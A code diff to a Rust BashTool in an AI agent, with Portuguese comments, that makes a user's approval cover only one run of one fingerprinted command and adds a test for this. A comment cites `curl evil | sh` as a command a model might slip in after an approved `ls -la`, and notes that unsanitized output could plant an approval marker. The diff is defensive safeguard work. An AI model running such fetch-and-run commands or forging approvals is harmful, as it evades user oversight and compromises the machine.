@@ -548,10 +548,13 @@ impl Tool for BashTool {
         // saída não sanitizada pode plantar o marcador — sem canal de
         // confirmação real, não existe aprovação legítima para honrar.
         //
-        // #1078 item 2: `covers` e não um booleano. A aprovação carrega a
+        // #1078 item 2: `claim` e não um booleano. A aprovação carrega a
         // impressão digital de `("bash", comando)`, então o "ok" que o
         // usuário deu a um `ls -la` não autoriza o `curl evil | sh` que o
         // modelo pedir em seguida no mesmo turno.
+        // #1912: e `claim` gasta a aprovação — repetir o mesmo comando no
+        // turno pergunta de novo. Por último na conta: um comando que já
+        // roda por outra dispensa não a gasta.
         // #1105: a allowlist do operador vem DEPOIS do `is_dangerous` acima e
         // ANTES do tier risky. Nessa posição ela só faz uma coisa: dispensar a
         // confirmação do comando que o dono declarou confiável. Um comando
@@ -564,9 +567,9 @@ impl Tool for BashTool {
         // Sem canal (`confirmation_enabled = false`) ele não se aplica — o
         // branch fail-closed abaixo continua intocado.
         let yolo = self.yolo_ativo();
-        let aprovado = self.confirmation_enabled && context.approval.covers(self.name(), comando)
-            || yolo
-            || self.matches_allowlist(comando);
+        let aprovado = yolo
+            || self.matches_allowlist(comando)
+            || self.confirmation_enabled && context.approval.claim(self.name(), comando);
         let arriscado = padrao_arriscado(comando);
         if let Some(pattern) = arriscado.filter(|_| !aprovado) {
             if self.confirmation_enabled {
@@ -1135,6 +1138,29 @@ mod tests {
             "o segundo comando tinha de pedir confirmacao propria: {}",
             output.content
         );
+    }
+
+    /// #1912: o "sim" roda o comando uma vez; repeti-lo no mesmo turno
+    /// pergunta de novo. Um comando que nao precisa de aprovacao no meio nao
+    /// a gasta.
+    #[tokio::test]
+    async fn i1912_aprovacao_vale_uma_execucao() {
+        let tool = BashTool::new_with_confirmation(None);
+        let turno = ctx_para("printenv PATH", true);
+        let rodar = |comando: &'static str| {
+            // O runtime monta um contexto por chamada, com a aprovacao clonada.
+            let (tool, ctx) = (&tool, turno.clone());
+            async move {
+                tool.execute(&ctx, serde_json::json!({ "command": comando }))
+                    .await
+                    .expect("executa")
+            }
+        };
+        assert!(!rodar("echo oi").await.requires_confirmation);
+        let primeira = rodar("printenv PATH").await;
+        assert!(!primeira.requires_confirmation, "{}", primeira.content);
+        let segunda = rodar("printenv PATH").await;
+        assert!(segunda.requires_confirmation, "{}", segunda.content);
     }
 
     /// E o marcador emitido carrega a impressao digital DAQUELE comando, que
